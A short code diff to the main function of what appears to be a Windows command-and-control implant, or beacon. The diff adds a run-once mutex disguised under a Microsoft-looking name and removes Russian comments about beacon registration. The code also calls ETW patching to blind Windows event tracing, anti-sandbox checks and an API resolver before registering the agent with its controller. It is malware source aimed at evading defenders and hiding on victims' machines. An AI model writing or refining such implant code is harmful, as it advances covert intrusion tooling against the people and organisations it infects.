@@ -1,15 +1,24 @@
+#include <windows.h>
 #include "core/agent.h"
 #include "core/AgentConfig.h"
+#include "api_resolver/resolver.h"
 #include "Utils/etw_patching.h"
 #include "anti-sandbox/antisandbox.h"
+
+static bool AlreadyRunning() {
+    HANDLE h = CreateMutexW(nullptr, FALSE, L"Local\\Microsoft\\InputHost_Mtx");
+    if (!h) return false;
+    return GetLastError() == ERROR_ALREADY_EXISTS;
+}
+
 int main() {
+
+    if (AlreadyRunning()) return 0;
 
     etwpatching();
     AgentConfig cfg  = GetAgentConfig();
     TargetInfo  info = {};
 
-    // Регистрируемся: выходим на ПЕРВОМ успехе, не копим провалы.
-    // Транзиентный сбой одной попытки не должен убивать весь бикон.
     bool registered = false;
     for (int i = 0; i < 5; i++) {
         MyString id = RegisterAgent(info, cfg);
